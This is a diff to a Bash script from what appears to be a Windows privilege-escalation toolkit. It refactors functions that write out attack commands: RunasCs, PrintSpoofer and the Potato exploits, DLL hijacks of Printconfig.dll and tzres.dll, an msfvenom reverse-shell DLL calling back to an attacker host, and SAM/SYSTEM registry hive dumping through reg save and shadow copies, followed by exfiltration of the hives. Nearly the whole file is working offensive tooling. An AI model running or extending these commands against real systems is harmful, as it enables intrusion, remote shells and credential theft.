@@ -64,6 +64,15 @@ windows_escalate_strategy() {
 
 }
 
+set_windows_temp_dir() {
+    if [[ -z $temp_dir ]]; then
+        temp_dir="C:\\Windows\\Tasks"
+    fi
+    if [[ ! -z $temp_dir ]]; then
+        temp_dir="${temp_dir%\\}"
+    fi
+}
+
 create_add_user() {
     local username="$1"
     local password="$2"
@@ -260,9 +269,7 @@ create_se_restore_abuse() {
     if [[ -z $cmd ]]; then
         cmd=$(get_powershell_interactive_shell)
     fi
-    if [[ -z $temp_dir ]]; then
-        temp_dir="C:\\Windows\\Temp"
-    fi
+    set_windows_temp_dir
     create_run_windows_exe
     output_cmd+="$(generate_windows_download "SeRestoreAbuse.exe")"
     output_cmd+=".\\SeRestoreAbuse.exe $temp_dir\\run_windows.exe;"
@@ -372,23 +379,29 @@ download_runas() {
         return 1
     fi
     popd || return 1 >/dev/null
-    cmd=$(generate_windows_download "runascs/RunasCs.exe" "RunasCs.exe")
-    echo "$cmd"
+    output_cmd=$(generate_windows_download "runascs/RunasCs.exe" "RunasCs.exe")
+    echo "$output_cmd"
 }
 
-perform_runas() {
+perform_runas() {    
+    download_runas
+    set_windows_temp_dir
+    output_cmd="cd $temp_dir; $output_cmd"
     if [[ -z $cmd ]]; then
         cmd=$(get_powershell_interactive_shell)
-        cmd=$(create_run_windows_exe)
-        cmd="cd C:\windows\temp; $cmd"
-        cmd=$(encode_powershell "$cmd")
+        output_cmd+=$(create_run_windows_exe)
+        cmd="$temp_dir/run_windows.exe"
     fi
     if [[ -z "$domain" ]]; then
         domain_option=""
     else
         domain_option="-d $domain"
-    fi    
-    cmd=".\RunasCs.exe $domain_option $username $password \"$cmd\" $runas_additional_options;"
+    fi
+    output_cmd+=".\RunasCs.exe $username $password \"$cmd\" $domain_option $runas_additional_options;"
+    echo "$output_cmd"
+    output_cmd=$(encode_powershell "$output_cmd")
+    echo "$output_cmd"
+
 }
 
 perform_semanagevolume_exploit() {
@@ -403,9 +416,10 @@ perform_semanagevolume_exploit() {
         wget "$url" -O SeManageVolumeExploit.exe >> $trail_log
     fi
     popd || return 1
-    echo 'cd C:\windows\temp;'
-    generate_windows_download "$exploit_dir/SeManageVolumeExploit.exe" "SeManageVolumeExploit.exe"    
-    echo '.\SeManageVolumeExploit.exe;'
+    set_windows_temp_dir
+    echo "cd $temp_dir;"
+    generate_windows_download "$exploit_dir/SeManageVolumeExploit.exe" "$temp_dir\\SeManageVolumeExploit.exe"
+    echo "$temp_dir\\SeManageVolumeExploit.exe;"
     create_run_windows_dll
     perform_printerconfig_dll_hijack
     perform_tzres_dll_hijack
@@ -417,8 +431,8 @@ perform_printerconfig_dll_hijack() {
         create_run_windows_dll
     fi
     #echo 'move C:\Windows\System32\spool\drivers\x64\3\Printconfig.dll C:\Windows\System32\spool\drivers\x64\3\Printconfig.old.dll'
-    echo "cd C:\windows\temp;"
-    echo 'copy .\run_windows.dll C:\Windows\System32\spool\drivers\x64\3\Printconfig.dll;'
+    set_windows_temp_dir
+    echo "copy $temp_dir\\run_windows.dll C:\Windows\System32\spool\drivers\x64\3\Printconfig.dll;"
     echo '$type = [Type]::GetTypeFromCLSID("{854A20FB-2D44-457D-992F-EF13785D2B51}");'
     echo '$object = [Activator]::CreateInstance($type);'
 }
@@ -427,7 +441,8 @@ perform_tzres_dll_hijack() {
     if [[ ! -z $create_dll ]] && [[ $create_dll == "true" ]]; then
         create_run_windows_dll
     fi
-    echo 'copy .\run_windows.dll C:\Windows\System32\wbem\tzres.dll'
+    set_windows_temp_dir
+    echo "copy $temp_dir\\run_windows.dll C:\Windows\System32\wbem\tzres.dll;"
     echo "systeminfo"
 }
 
@@ -471,7 +486,7 @@ perform_printspoofer() {
         echo "Downloading PrintSpoofer..." >> $trail_log
         wget "$printspoofer_url" -O printspoofer.exe >> $trail_log
     fi    
-    temp_dir="C:\windows\temp"
+    set_windows_temp_dir
     echo "cd $temp_dir;"
     generate_windows_download "printspoofer.exe"
     if [[ -z "$cmd" ]]; then
@@ -494,7 +509,7 @@ perform_god_potato() {
         echo "Downloading GodPotato..." >> $trail_log
         wget "$god_potato_url" -O god_potato.exe >> $trail_log
     fi
-    echo 'cd C:\windows\temp;'
+    echo 'cd C:\windows\tasks;'
     generate_windows_download "god_potato.exe"
     if [[ -z "$cmd" ]]; then
         cmd=$(get_powershell_interactive_shell)
@@ -508,7 +523,8 @@ perform_sigma_potato() {
         echo "Downloading SigmaPotato..." >> $trail_log
         wget "$sigma_potato_url" -O sigma_potato.exe >> $trail_log
     fi
-    echo 'cd C:\windows\temp;'
+    set_windows_temp_dir
+    echo "cd $temp_dir;"
     generate_windows_download "sigma_potato.exe"
     if [[ -z "$cmd" ]]; then
         cmd=$(get_powershell_interactive_shell)
@@ -537,7 +553,8 @@ perform_juicy_potato(){
         echo "Downloading JuicyPotato..." >> $trail_log
         wget "$url" -O JuicyPotato.exe >> $trail_log
     fi
-    echo 'cd C:\windows\temp;'
+    set_windows_temp_dir
+    echo "cd $temp_dir;"
     generate_windows_download "JuicyPotato.exe"
     if [[ -z "$cmd" ]]; then
         cmd="whoami"
@@ -552,7 +569,8 @@ perform_local_potato() {
         wget "$url" -O LocalPotato.zip >> $trail_log
         unzip LocalPotato.zip
     fi
-    echo 'cd C:\windows\temp;'
+    set_windows_temp_dir
+    echo "cd $temp_dir;"
     generate_windows_download "LocalPotato.exe"
     if [[ -z "$cmd" ]]; then
         cmd=$(get_powershell_interactive_shell)
@@ -568,7 +586,8 @@ perform_full_powers() {
         echo "Downloading FullPowers..." >> $trail_log
         wget "$url" -O FullPowers.exe >> $trail_log
     fi
-    echo 'cd C:\windows\temp;'
+    set_windows_temp_dir
+    echo "cd $temp_dir;"
     generate_windows_download "FullPowers.exe"
     echo '.\FullPowers.exe;'
 
@@ -586,7 +605,8 @@ perform_cve_2018_16156() {
         searchsploit -m 49382
     fi
     msfvenom -p windows/shell_reverse_tcp -f dll -o UninOldIS.dll LHOST=$host_ip LPORT=$host_port
-    echo 'cd c:\windows\temo;'
+    set_windows_temp_dir
+    echo "cd $temp_dir;"
     generate_windows_download "$cve_dir/49382.ps1" "49382.ps1"
     generate_windows_download "$cve_dir/UninOldIS.dll" "UninOldIS.dll"
     popd || return 1
@@ -737,74 +757,6 @@ generate_dll_proxy() {
     create_windows_dll_in_windows
 }
 
-create_windows_dll_in_windows() {
-    local command=""
-    if [[ -z $zip_program_path ]]; then
-        zip_program_path="C:\\Program Files\\7-Zip\\7z.exe"
-    fi
-    if [[ -z "$cpp_project_dir" ]]; then
-        cpp_project_dir="cpp_project"
-    fi
-    if [[ ! -d "$cpp_project_dir" ]]; then
-        mkdir "$cpp_project_dir"
-    fi
-    if [[ ! -z "$cmd" ]] && [[ -z "$command" ]]; then
-        command="$cmd"
-    fi
-    if [[ -z "$command" ]]; then
-        command=$(get_powershell_interactive_shell)
-    fi
-    if [ -z "$windows_target_filename" ]; then
-        windows_target_filename="exploit"
-    fi
-    if [[ -z "$project_zip_file" ]]; then
-        project_zip_file="$cpp_project_dir.zip"
-    fi
-    if [[ -z "$cpp_file_location" ]]; then
-        cpp_file_location="$SCRIPTDIR/../c/run_windows_dll.cpp"
-    fi
-    local cpp_project_file_location="$cpp_project_dir/$windows_target_filename.cpp"
-    cp "$cpp_file_location" "$cpp_project_file_location"
-    if [[ -z $cpp_project_output_dir ]]; then
-        cpp_project_output_dir="$cpp_project_dir/output"
-    fi
-    if [[ -d "$cpp_project_output_dir" ]]; then
-        rm -rf "$cpp_project_output_dir"
-    fi
-    if [[ ! -d "$cpp_project_output_dir" ]]; then
-        mkdir -p "$cpp_project_output_dir"
-    fi
-    string_length=${#command}
-    echo "The length of the cmd string is: $string_length" >> $trail_log
-    command=$(echo $command | sed -E 's/"/\\"/g')
-    command=$(escape_sed "$command")
-    sed -E -i "s/\{command\}/$command/g" "$cpp_project_file_location"
-    cp "$SCRIPTDIR/../ps1/compile_visualstudio_cpp.ps1" .
-    sed -E -i "s/\{cpp_source\}/$windows_target_filename.cpp/g" compile_visualstudio_cpp.ps1
-    if [[ ! -z "$cpp_args" ]]; then
-        sed -E -i "s/\{cpp_args\}/$cpp_args/g" compile_visualstudio_cpp.ps1
-    else
-        sed -E -i "s/\{cpp_args\}/\/LD/g" compile_visualstudio_cpp.ps1
-    fi
-    cp compile_visualstudio_cpp.ps1 "$cpp_project_dir/"
-    if [[ -f "$project_zip_file" ]]; then
-        rm "$project_zip_file"
-    fi
-    zip -r "$project_zip_file" "$cpp_project_dir"
-    scp "$project_zip_file" "$windows_username@$windows_computername:~/$project_zip_file" 
-    local clean_command="del /S /Q /F $cpp_project_dir && rmdir /S /Q $cpp_project_dir"
-    local build_command="tar -xf $project_zip_file && cd $cpp_project_dir && powershell -ExecutionPolicy Bypass -File compile_visualstudio_cpp.ps1"
-    local hide_command="attrib +h $cpp_project_dir/$windows_target_filename.dll"
-    local zip_command="del $project_zip_file && cd /D $cpp_project_dir && \"$zip_program_path\" a -tzip ..\\$project_zip_file $windows_target_filename.dll"
-    ssh $windows_username@$windows_computername "$clean_command"
-    ssh $windows_username@$windows_computername "$build_command"
-    ssh $windows_username@$windows_computername "$hide_command"
-    ssh $windows_username@$windows_computername "$zip_command"
-    scp "$windows_username@$windows_computername:~/$project_zip_file" $cpp_project_output_dir
-    generate_windows_download "$cpp_project_output_dir/$project_zip_file" "$project_zip_file"
-    echo "tar -xf $project_zip_file"
-}
-
 #remote reg save
 #when you have backup operators of the domain
 #https://github.com/snovvcrash/RemoteRegSave
@@ -829,16 +781,17 @@ perform_remote_regsave() {
 }
 
 perform_local_regsave() {
-    echo 'reg save hklm\sam C:\windows\temp\sam.hive'
-    echo 'reg save hklm\system C:\windows\temp\system.hive'
+    set_windows_temp_dir
+    echo "reg save hklm\sam $temp_dir/sam.hive"
+    echo "reg save hklm\system $temp_dir/system.hive"
     if [ -z "$target_sam" ]; then
         target_sam=sam.hive
     fi
     if [ -z "$target_system" ]; then
         target_system=system.hive
     fi
-    upload_file "$target_sam"
-    upload_file "$target_system"
+    upload_file "$target_sam" "$temp_dir\\$target_sam"
+    upload_file "$target_system" "$temp_dir\\$target_system"
 }
 
 perform_shadowcopy() {
@@ -853,16 +806,11 @@ perform_shadowcopy() {
     if [ -z "$target_system" ]; then
         target_system=system.hive
     fi
-    if [[ -z "$temp_dir" ]]; then
-        temp_dir="C:\\Windows\\Temp"
-    fi
-    if [[ ! -z $temp_dir ]]; then
-        temp_dir="${temp_dir%\\}\\"
-    fi
-    echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SAM $temp_dir$target_sam"
-    echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SYSTEM $temp_dir$target_system"
-    upload_file "$target_sam" "$temp_dir$target_sam"
-    upload_file "$target_system" "$temp_dir$target_system"
+    set_windows_temp_dir
+    echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SAM $temp_dir\\$target_sam"
+    echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SYSTEM $temp_dir\\$target_system"
+    upload_file "$target_sam" "$temp_dir\\$target_sam"
+    upload_file "$target_system" "$temp_dir\\$target_system"
 }
 
 create_windows_scheduled_task() {
